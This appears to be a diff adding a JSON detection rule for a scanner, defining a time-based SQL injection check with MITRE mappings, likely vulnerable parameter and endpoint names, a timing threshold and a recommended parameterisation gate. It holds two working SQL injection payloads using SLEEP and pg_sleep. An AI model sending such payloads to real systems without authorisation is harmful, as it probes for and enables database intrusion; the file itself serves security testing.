@@ -1,0 +1,12 @@
+{
+  "id": "sqli_timing",
+  "name": "Timing SQLi Repeatable Delta Proof",
+  "primitive": "CONTROL_PLANE_CROSSING",
+  "mitre": ["T1190 (Exploit Public-Facing App)", "T1059 (Command Interpreter)"],
+  "param_hints": ["q", "search", "filter", "id", "query", "sort"],
+  "endpoint_hints": ["/search", "/db", "/query", "/users", "/items"],
+  "payloads": ["1' AND SLEEP(2)--", "1 OR pg_sleep(2)--"],
+  "oracle": "TIMING_DELTA",
+  "min_delta_ms": 1500,
+  "recommended_gate": "Parameterized_Strict_Gate"
+}
